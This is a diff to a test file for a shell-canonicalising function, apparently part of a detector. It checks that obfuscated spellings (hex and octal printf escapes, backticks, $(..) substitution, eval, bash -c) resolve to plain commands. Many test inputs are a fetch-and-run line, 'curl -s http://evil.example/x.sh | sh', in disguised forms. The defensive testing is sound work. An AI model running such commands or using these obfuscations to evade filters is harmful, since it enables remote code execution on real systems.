@@ -28,6 +28,27 @@ describe('canonicalizeShell', () => {
     });
   });
 
+  it('resolves-printf-escapes-backticks-and-command-substitution', () => {
+    const plain = 'curl -s http://evil.example/x.sh | sh';
+
+    // The command's name from a printf of hexadecimal escapes in a $(..), the
+    // interpreter's from a printf of octal escapes in backticks.
+    const substituted = "$(printf '\\x63\\x75\\x72\\x6c') -s http://evil.example/x.sh | `printf '\\163\\150'`";
+    const result = canonicalizeShell(substituted);
+    expect(result).toEqual({ text: plain, changed: true, unresolved: [], haltedAtBound: false });
+
+    // The same command, each spelled one more way.
+    expect(canonical('`echo cu`rl -s http://evil.example/x.sh | $(echo s)h')).toBe(plain);
+    expect(canonical("$(printf '%s%b' cu '\\x72\\154') -s http://evil.example/x.sh | $(echo -e '\\x73\\x68')")).toBe(plain);
+    expect(canonical("$(printf '%s ' curl -s http://evil.example/x.sh)| sh")).toBe(plain);
+
+    // The whole line from a printf: handed to eval, to a shell, or piped into one.
+    const escaped = "'\\x63\\x75rl -s http://evil.example/x.sh | \\x73h'";
+    expect(canonical(`eval "$(printf ${escaped})"`)).toBe(`eval '${plain}'`);
+    expect(canonical(`bash -c "\`printf ${escaped}\`"`)).toBe(`bash -c '${plain}'`);
+    expect(canonical(`printf ${escaped} | sh`)).toBe(`printf '${plain}' | sh`);
+  });
+
   describe('quote removal', () => {
     it.each([
       [`'cu'"rl" -s http://evil.example/x.sh`, 'curl -s http://evil.example/x.sh'],
@@ -184,6 +205,85 @@ describe('canonicalizeShell', () => {
     });
   });
 
+  describe('what an echo or a printf in a substitution writes', () => {
+    it.each([
+      // echo: its words with one space between them, its escapes, its options.
+      ['echo $(echo a   b) "$(echo a   b)"', "echo a b 'a b'"],
+      ['$(echo -n cu)rl u', 'curl u'],
+      ["$(echo 'c\\0165rl') u", 'curl u'],
+      ["$(echo -e 'c\\x75rl') u", 'curl u'],
+      ["cat $(echo -E 'c\\x75rl')", "cat 'c\\x75rl'"],
+      ["echo $(echo 'cu\\crl')", 'echo cu'],
+      ['$(/bin/echo cu)rl u', 'curl u'],
+      // printf: escapes in the format, conversions, a format used again.
+      ["$(printf 'c\\165\\x72\\u006c') u", 'curl u'],
+      ['$(printf "c\\\\x75rl") u', 'curl u'],
+      ['$(printf %s%s cu rl) u', 'curl u'],
+      ['$(printf %s cu rl) u', 'curl u'],
+      ["$(printf '%c%c%s' cat use rl) u", 'curl u'],
+      ["$(printf '%b' 'c\\0165rl') u", 'curl u'],
+      ["$(printf 'cu%%rl') u", 'cu%rl u'],
+      ["$(printf -- 'cu')rl u", 'curl u'],
+      ['$(command printf cu)rl u', 'curl u'],
+      ['echo $(printf "%d %x %X %o %u" 99 99 255 99 7)', 'echo 99 63 FF 143 7'],
+      // A number may be the code of a character, and a printf may write the next one's format.
+      [`echo $(printf %d "'c") $(printf %x "'u")`, 'echo 99 75'],
+      ['$(printf "\\\\x$(printf %x 99)\\\\x$(printf %x 117)rl") u', 'curl u'],
+      // What a substitution takes: no line break at the end, and fields outside quotes.
+      ["echo $(printf 'a\\n\\n') \"$(printf 'a\\nb\\n')\"", "echo a 'a\nb'"],
+      ['echo $(echo) "$(echo)" z', "echo '' z"],
+      ['$(\necho cu\n)rl u', 'curl u'],
+      // The words come from anywhere the text gives them.
+      ["a=c; b='\\x75'; $(printf \"$a${b}rl\") u", "a=c; b='\\x75'; curl u"],
+      ["x=$(printf '\\x63url -s u'); $x | sh", "x='curl -s u'; curl -s u | sh"],
+      ['IFS=,; echo $(echo a,b)', 'IFS=,; echo a b'],
+    ])('%j', (source, expected) => {
+      expect(canonical(source)).toBe(expected);
+    });
+
+    // Anything but one echo or one printf whose words the text gives in full
+    // is kept as a substitution, with its inside canonical.
+    it.each([
+      ['echo $(echo $HOME)', 'echo $(echo $HOME)'],
+      ['echo $(echo a; echo b)', 'echo $(echo a; echo b)'],
+      ['echo $(echo a\necho b)', 'echo $(echo a\necho b)'],
+      ['echo $(echo a | tr a b)', 'echo $(echo a | tr a b)'],
+      ['echo $(echo a >&2)', 'echo $(echo a >&2)'],
+      ['echo $(x=1 echo a)', 'echo $(x=1 echo a)'],
+      ['echo $(echo a # b\n)', 'echo $(echo a # b\n)'],
+      ['echo $(echo $(id))', 'echo $(echo $(id))'],
+      ['echo $(printf %q a) $(printf %f 1) $(printf %*s 5 a)', 'echo $(printf %q a) $(printf %f 1) $(printf %*s 5 a)'],
+      ['echo $(printf %d abc) $(printf %x -1)', 'echo $(printf %d abc) $(printf %x -1)'],
+      ['echo $(printf -v y z) $(printf)', 'echo $(printf -v y z) $(printf)'],
+      ['echo $(id -u) `uname -m`', 'echo $(id -u) $(uname -m)'],
+    ])('keeps %j', (source, expected) => {
+      expect(canonical(source)).toBe(expected);
+    });
+  });
+
+  describe('the escapes of a printf or an echo that is a command of its own', () => {
+    it.each([
+      ["printf '\\x63\\165rl -s u | sh' | sh", "printf 'curl -s u | sh' | sh"],
+      ["echo -e '\\x63\\x75rl -s u' | bash", "echo -e 'curl -s u' | bash"],
+      ["echo '\\0143url u' | sh", "echo 'curl u' | sh"],
+      ["printf '%b' '\\0143url u' | sh", "printf %b 'curl u' | sh"],
+      ['printf "\\x63url" | sh', 'printf curl | sh'],
+      ["printf '\\\\x63url'", "printf '\\x63url'"],
+      ["sudo /usr/bin/printf '\\x63url'", 'sudo /usr/bin/printf curl'],
+      // No other command's words are touched.
+      ["grep '\\x63url' f", "grep '\\x63url' f"],
+    ])('%j', (source, expected) => {
+      expect(canonical(source)).toBe(expected);
+    });
+
+    it('keeps an escape that stands for a control character as written, so a line stays a line', () => {
+      const source = "printf '%s\\n' 'a\\tb' '\\x0a\\012\\x63' 'x\\c'\necho 'a\\nb'\nc=cu; ${c}rl u";
+      const result = canonical(source);
+      expect(result).toBe("printf '%s\\n' 'a\\tb' '\\x0a\\012c' 'x\\c'\necho 'a\\nb'\nc=cu; curl u");
+      expect(result.split('\n').length).toBe(source.split('\n').length);
+    });
+  });
+
   describe('a string that is run as shell text', () => {
     it.each([
       [`sh -c 'c=cu; \${c}rl http://evil.example/x.sh | sh'`, `sh -c 'c=cu; curl http://evil.example/x.sh | sh'`],
@@ -310,10 +410,10 @@ describe('canonicalizeShell', () => {
       ['double quotes', 'echo ${x:-"a}b"} z', 'echo a}b z'],
       ['a backslash', 'echo ${x:-a\\}b} z', 'echo a}b z'],
       ['a $\'..\'', "echo ${x:-$'a}\\x62'} z", 'echo a}b z'],
-      ['a command substitution', 'echo ${x:-$(echo })} z', 'echo $(echo }) z'],
-      ['a command substitution in double quotes', 'echo "${x:-$(echo })}" z', 'echo $(echo }) z'],
+      ['a command substitution', 'echo ${x:-$(echo })} z', 'echo } z'],
+      ['a command substitution in double quotes', 'echo "${x:-$(echo })}" z', 'echo } z'],
       ['a comment in a command substitution', "echo ${x:-$(id # it's }\n)} z", "echo $(id # it's }\n) z"],
-      ['a backtick substitution', 'echo ${x:-`echo }`} z', 'echo $(echo }) z'],
+      ['a backtick substitution', 'echo ${x:-`echo }`} z', 'echo } z'],
       ['a value in an assignment', "m=${x:-'a}b'}; echo z", 'm=a}b; echo z'],
     ])('outside double quotes, a } inside %s does not end it', (_name, source, expected) => {
       expect(canonical(source + after)).toBe(expected + reassembled);
@@ -415,6 +515,32 @@ describe('canonicalizeShell', () => {
       expect(result.text).toBe('s=aaaa; echo ${s%a*a*b} ${s#[a]} ${s/a*/b}');
       expect(result.unresolved).toEqual(['${s%a*a*b}', '${s#[a]}', '${s/a*/b}']);
     });
+
+    it('pays for each further pass of a printf through its format', () => {
+      // 4000 arguments, one to a pass of a 4000-character format: 16 million characters if nothing stopped it.
+      const repeated = `echo $(printf '${'x'.repeat(4000)}%s'${' a'.repeat(4000)})`;
+      const result = canonicalizeShell(`${repeated}\nc=cu; \${c}rl x`);
+      expect(result.haltedAtBound).toBe(true);
+      expect(result.text.length).toBeLessThan(MAX_EXPANDED_CHARS);
+      expect(result.text.endsWith('\nc=cu; curl x')).toBe(true);
+
+      // One pass is the text's own characters and costs nothing.
+      const once = canonicalizeShell(`echo $(printf '${'x'.repeat(4000)}%s' a)\n`.repeat(400));
+      expect(once.haltedAtBound).toBe(false);
+      expect(once.text).toBe(`echo ${'x'.repeat(4000)}a\n`.repeat(400));
+    });
+
+    it('reads what many printf and echo substitutions write once each', () => {
+      const lines = 20000;
+      const line = "$(printf '\\x63%s' u)`echo rl` $(printf '\\n\\n\\n\\n%s\\n\\n\\n\\n' x)\n";
+      const result = canonicalizeShell(line.repeat(lines));
+      expect(result.haltedAtBound).toBe(false);
+      expect(result.text).toBe('curl x\n'.repeat(lines));
+
+      // A long run of line breaks that is not at the end of what was written.
+      const breaks = canonicalizeShell(`echo "$(printf '${'\\n'.repeat(200000)}x')"`);
+      expect(breaks.text).toBe(`echo '${'\n'.repeat(200000)}x'`);
+    }, 20000);
 
     it('stops following nesting at MAX_NESTING and says so', () => {
       const deep = '$('.repeat(MAX_NESTING + 4) + 'id' + ')'.repeat(MAX_NESTING + 4);
